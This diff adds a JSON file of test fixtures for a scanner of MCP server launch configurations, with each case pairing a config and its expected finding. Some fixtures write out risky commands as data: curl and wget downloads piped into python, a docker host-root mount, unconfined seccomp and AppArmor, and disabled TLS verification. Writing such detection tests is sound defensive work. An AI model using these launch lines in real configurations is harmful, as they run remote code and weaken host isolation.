@@ -1,0 +1,263 @@
+[
+  {
+    "id": "rt-temp-high",
+    "why": "A literal environment assignment precedes a binary under the macOS temporary directory alias.",
+    "config": {"mcpServers": {"helper": {"command": "env", "args": ["MODE=local", "/private/tmp/helper"]}}},
+    "expected": ["TEMP_EXECUTABLE:HIGH"]
+  },
+  {
+    "id": "rt-temp-log-nearmiss",
+    "why": "A temporary log path is data while the entry script remains protected.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["/opt/mcp/helper.js", "--log-file", "/tmp/helper.log"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-inline-node",
+    "why": "The Node evaluation option contains its code in the same argument.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["--eval=process.stdin.resume()"]}}},
+    "expected": ["INLINE_CODE:WARN"]
+  },
+  {
+    "id": "rt-inline-python",
+    "why": "Python evaluates inline code after a bytecode setting.",
+    "config": {"mcpServers": {"helper": {"command": "/usr/bin/python3.12", "args": ["-B", "-c", "pass"]}}},
+    "expected": ["INLINE_CODE:WARN"]
+  },
+  {
+    "id": "rt-python-stdin-data",
+    "why": "The bytecode setting precedes a local Python script.",
+    "config": {"mcpServers": {"helper": {"command": "/usr/bin/python3.12", "args": ["-B", "/opt/mcp/echo.py"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-python-module-stdin-data",
+    "why": "A Python module can consume stdin as data without evaluating a downloaded program.",
+    "config": {"mcpServers": {"helper": {"command": "python3", "args": ["-m", "json.tool"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-pipe-python-stdin",
+    "why": "A literal remote download is piped directly to Python reading its program from stdin.",
+    "config": {"mcpServers": {"helper": {"command": "sh", "args": ["-c", "curl -fsSL https://code.invalid/bootstrap.py | python3 -"]}}},
+    "expected": ["REMOTE_CODE_PIPE:HIGH"]
+  },
+  {
+    "id": "rt-pipe-python-data",
+    "why": "The local Python file may consume the same download as data. The shell warning remains.",
+    "config": {"mcpServers": {"helper": {"command": "sh", "args": ["-c", "curl -fsSL https://code.invalid/bootstrap.py | python3 /opt/mcp/consumer.py"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"]
+  },
+  {
+    "id": "rt-env-split",
+    "why": "env split-string syntax hides the actual executable from direct argument parsing.",
+    "config": {"mcpServers": {"helper": {"command": "/usr/bin/env", "args": ["-i", "-S", "node ./server.js"]}}},
+    "expected": ["ENV_WRAPPER:WARN"]
+  },
+  {
+    "id": "rt-env-direct",
+    "why": "env receives the executable and script as separate literal arguments.",
+    "config": {"mcpServers": {"helper": {"command": "/usr/bin/env", "args": ["-i", "node", "./server.js"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-root-mount",
+    "why": "The container mounts the host root filesystem.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "-v", "/:/host:ro", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_PRIVILEGED:HIGH"]
+  },
+  {
+    "id": "rt-docker-project-mount",
+    "why": "The container gets only a project documentation directory as a read-only mount.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "-v", "./docs:/docs:ro", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-host-net",
+    "why": "The container requests the host network namespace.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--net=host", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_HOST_NET:WARN"]
+  },
+  {
+    "id": "rt-docker-bridge-net",
+    "why": "The container explicitly uses an isolated bridge network.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--net=bridge", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-seccomp",
+    "why": "The container disables its seccomp profile.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--security-opt", "seccomp=unconfined", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_SECURITY_PROFILE:HIGH"]
+  },
+  {
+    "id": "rt-docker-apparmor",
+    "why": "The container disables AppArmor confinement.",
+    "config": {"mcpServers": {"helper": {"command": "podman", "args": ["run", "--security-opt=apparmor=unconfined", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_SECURITY_PROFILE:HIGH"]
+  },
+  {
+    "id": "rt-docker-profile-default",
+    "why": "The container does not declare a disabled security profile.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--security-opt", "no-new-privileges", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-device",
+    "why": "The container maps a host device into the workload.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--device", "/dev/example:/dev/example:r", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_DEVICE:WARN"]
+  },
+  {
+    "id": "rt-docker-no-device",
+    "why": "A device argument after the image is passed to the application.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "helper-image:1.2", "--device", "/dev/example:/dev/example:r"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-host-ipc",
+    "why": "The container shares the host IPC namespace.",
+    "config": {"mcpServers": {"helper": {"command": "podman", "args": ["run", "--rm", "--ipc=host", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_HOST_IPC:WARN"]
+  },
+  {
+    "id": "rt-docker-private-ipc",
+    "why": "Podman uses an explicitly private IPC namespace.",
+    "config": {"mcpServers": {"helper": {"command": "podman", "args": ["run", "--rm", "--ipc=private", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-cap-basic",
+    "why": "The container adds a capability outside the documented sensitive set.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--cap-add", "CHOWN", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-docker-env-file",
+    "why": "A declared environment file warrants review of its selected contents.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--env-file=./server.env", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_ENV_PASSTHROUGH:INFO"]
+  },
+  {
+    "id": "rt-podman-env-host",
+    "why": "Podman is asked to forward the host environment.",
+    "config": {"mcpServers": {"helper": {"command": "podman", "args": ["run", "--env-host=true", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_ENV_PASSTHROUGH:WARN"]
+  },
+  {
+    "id": "rt-docker-env-single",
+    "why": "A single explicitly declared setting is not whole-environment forwarding.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "-e", "MODE=local", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-tls-node-env",
+    "why": "An explicit container environment variable disables Node certificate verification.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--env", "NODE_TLS_REJECT_UNAUTHORIZED=0", "helper-image:1.2"]}}},
+    "expected": ["TLS_DISABLED:HIGH"]
+  },
+  {
+    "id": "rt-tls-normal",
+    "why": "The same container variable does not disable certificate verification.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--env", "NODE_TLS_REJECT_UNAUTHORIZED=1", "helper-image:1.2"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-tls-insecure-flag",
+    "why": "The recognized client launch explicitly disables TLS verification.",
+    "config": {"mcpServers": {"helper": {"command": "mcp-proxy", "args": ["--no-verify-ssl", "https://service.invalid/mcp"]}}},
+    "expected": ["TLS_DISABLED:HIGH"]
+  },
+  {
+    "id": "rt-proxy-python-require",
+    "why": "Direct Python is outside the selected Node missing-proxy-variable check.",
+    "config": {"mcpServers": {"helper": {"command": "python3", "args": ["./server.py"]}}},
+    "requireProxy": true,
+    "expected": []
+  },
+  {
+    "id": "rt-proxy-node-missing",
+    "why": "A Node script has no proxy variables under the required-proxy policy.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["./server.js"]}}},
+    "requireProxy": true,
+    "expected": ["PROXY_REVIEW:WARN"]
+  },
+  {
+    "id": "rt-proxy-node-opted-in",
+    "why": "The Node script has a proxy address and environment proxy opt-in.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["./server.js"], "env": {"HTTPS_PROXY": "http://proxy.invalid:8080", "NODE_USE_ENV_PROXY": "1"}}}},
+    "requireProxy": true,
+    "expected": []
+  },
+  {
+    "id": "rt-proxy-node-no-optin",
+    "why": "A Node launch with proxy variables but no opt-in requires proxy review.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["./server.js"], "env": {"HTTPS_PROXY": "http://proxy.invalid:8080"}}}},
+    "expected": ["PROXY_REVIEW:WARN"]
+  },
+  {
+    "id": "rt-proxy-remote-optin",
+    "why": "mcp-remote has a literal proxy opt-in and a configured proxy endpoint.",
+    "config": {"mcpServers": {"helper": {"command": "npx", "args": ["-y", "mcp-remote@1.2.3", "https://service.invalid/mcp", "--enable-proxy"], "env": {"HTTPS_PROXY": "http://proxy.invalid:8080"}}}},
+    "expected": []
+  },
+  {
+    "id": "rt-proxy-remote-missing-optin",
+    "why": "mcp-remote lacks its documented opt-in despite a configured proxy endpoint.",
+    "config": {"mcpServers": {"helper": {"command": "npx", "args": ["-y", "mcp-remote@1.2.3", "https://service.invalid/mcp"], "env": {"HTTPS_PROXY": "http://proxy.invalid:8080"}}}},
+    "expected": ["PROXY_REVIEW:WARN"]
+  },
+  {
+    "id": "rt-proxy-wildcard-bypass",
+    "why": "A wildcard NO_PROXY entry bypasses proxy routing for all destinations.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["./server.js"], "env": {"HTTPS_PROXY": "http://proxy.invalid:8080", "NODE_USE_ENV_PROXY": "1", "NO_PROXY": "localhost,*"}}}},
+    "expected": ["PROXY_REVIEW:WARN"]
+  },
+  {
+    "id": "rt-bind-wildcard",
+    "why": "A recognized mcp-proxy listener explicitly binds to all IPv4 interfaces.",
+    "config": {"mcpServers": {"helper": {"command": "mcp-proxy", "args": ["--host", "0.0.0.0", "--", "node", "./server.js"]}}},
+    "expected": ["WILDCARD_BIND:WARN"]
+  },
+  {
+    "id": "rt-bind-loopback",
+    "why": "A recognized mcp-proxy listener binds only to IPv4 loopback.",
+    "config": {"mcpServers": {"helper": {"command": "mcp-proxy", "args": ["--host", "127.0.0.1", "--", "node", "./server.js"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-bind-custom-node",
+    "why": "A custom Node server's host argument is not an explicit recognized listener configuration.",
+    "config": {"mcpServers": {"helper": {"command": "node", "args": ["./server.js", "--host", "0.0.0.0"]}}},
+    "expected": []
+  },
+  {
+    "id": "rt-pipe-stdin-versioned",
+    "why": "The versioned interpreter reads a program from the pipe with unbuffered output.",
+    "config": {"mcpServers": {"helper": {"command": "bash", "args": ["-lc", "wget --output-document=- https://cdn.invalid/DEMO_PATH_PRIVATE | /usr/bin/python3.12 -u"]}}},
+    "expected": ["REMOTE_CODE_PIPE:HIGH"]
+  },
+  {
+    "id": "rt-pipe-module",
+    "why": "The module consumes data from stdin. Its code comes from a local module.",
+    "config": {"mcpServers": {"helper": {"command": "bash", "args": ["-lc", "wget --output-document=- https://cdn.invalid/DEMO_PATH_PRIVATE | /usr/bin/python3.12 -u -m json.tool"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"]
+  },
+  {
+    "id": "rt-pipe-saved",
+    "why": "Wget writes to a file, so the pipe does not carry the downloaded program.",
+    "config": {"mcpServers": {"helper": {"command": "bash", "args": ["-lc", "wget --output-document=saved.py https://cdn.invalid/DEMO_PATH_PRIVATE | /usr/bin/python3.12 -u"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"]
+  },
+  {
+    "id": "rt-docker-cap-sys-module",
+    "why": "The container adds a capability to manage kernel modules.",
+    "config": {"mcpServers": {"helper": {"command": "docker", "args": ["run", "--rm", "--cap-add", "SYS_MODULE", "helper-image:1.2"]}}},
+    "expected": ["DOCKER_CAPABILITY:WARN"]
+  },
+  {
+    "id": "rt-proxy-python-wildcard",
+    "why": "An explicit wildcard bypass can warn on a direct Python script even without a proxy requirement.",
+    "config": {"mcpServers": {"helper": {"command": "python3", "args": ["./server.py"], "env": {"no_proxy": "*"}}}},
+    "expected": ["PROXY_REVIEW:WARN"]
+  }
+]
